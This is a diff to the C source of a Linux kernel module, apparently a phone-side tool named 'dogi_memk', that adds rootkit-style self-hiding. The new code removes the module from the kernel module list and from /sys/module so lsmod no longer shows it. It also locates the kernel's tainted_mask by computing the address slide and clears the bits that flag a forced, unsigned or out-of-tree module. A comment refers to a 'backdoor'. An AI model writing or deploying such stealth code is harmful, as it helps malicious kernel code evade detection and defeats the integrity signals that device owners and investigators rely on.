@@ -5,6 +5,7 @@
 // open of a known path (e.g. /proc/<pid>) is not blocked. Everything is restored on module unload.
 
 #include "hide.h"
+#include "ksyms.h"
 
 #include <linux/fs.h>
 #include <linux/namei.h>
@@ -13,6 +14,10 @@
 #include <linux/string.h>
 #include <linux/spinlock.h>
 #include <linux/path.h>
+#include <linux/module.h>
+#include <linux/list.h>
+#include <linux/kobject.h>
+#include <linux/printk.h>
 
 #define HIDE_MAX_NAMES 8
 #define HIDE_MAX_HOOKS 4
@@ -274,11 +279,63 @@ int memk_hide_file(const char *path, int enable)
 	return add_hidden_name(base);
 }
 
+/* --- Module self-hiding: drop dogi_memk from /proc/modules (lsmod), from /sys/module, and clear the
+ * taint bits that force-loading an unsigned out-of-tree module sets. Reversible so a clean shutdown can
+ * still rmmod; a crash while hidden means a reboot is needed, which is fine (the module is reloaded each
+ * boot anyway). The module list has no exported lock here, so this races a concurrent (un)load, which on
+ * a phone running one tool does not happen. --- */
+
+static bool mod_list_hidden;
+static struct list_head *mod_list_prev;
+static bool mod_kobj_hidden;
+static struct kobject *mod_kobj_parent;
+
+static void clear_taint(void)
+{
+	unsigned long slide = (unsigned long)&printk - KSYM_PRINTK_LINK;
+	unsigned long addr = KSYM_TAINTED_MASK_LINK + slide;
+
+	if (addr < 0xffffff0000000000UL) /* same guard as backdoor's is_kernel_ptr */
+		return;
+	/* tainted_mask lives in .bss (writable), so no RO alias is needed.
+	 * Bits: 1 TAINT_FORCED_MODULE, 12 TAINT_OUT_OF_TREE, 13 TAINT_UNSIGNED_MODULE. */
+	*(volatile unsigned long *)addr &= ~((1UL << 1) | (1UL << 12) | (1UL << 13));
+}
+
+int memk_hide_module(int enable)
+{
+	if (enable) {
+		if (!mod_list_hidden) {
+			mod_list_prev = THIS_MODULE->list.prev;
+			list_del(&THIS_MODULE->list);
+			mod_list_hidden = true;
+		}
+		if (!mod_kobj_hidden) {
+			mod_kobj_parent = THIS_MODULE->mkobj.kobj.parent;
+			kobject_del(&THIS_MODULE->mkobj.kobj);
+			mod_kobj_hidden = true;
+		}
+		clear_taint();
+	} else {
+		if (mod_list_hidden) {
+			list_add(&THIS_MODULE->list, mod_list_prev);
+			mod_list_hidden = false;
+		}
+		if (mod_kobj_hidden) {
+			kobject_add(&THIS_MODULE->mkobj.kobj, mod_kobj_parent, "%s", THIS_MODULE->name);
+			mod_kobj_hidden = false;
+		}
+	}
+	return 0;
+}
+
 void memk_hide_cleanup(void)
 {
 	unsigned long flags;
 	int i;
 	struct dir_hook taken[HIDE_MAX_HOOKS];
+
+	memk_hide_module(0); /* must be back in the module list before the module can be removed */
 
 	spin_lock_irqsave(&hide_lock, flags);
 	for (i = 0; i < HIDE_MAX_NAMES; i++) {
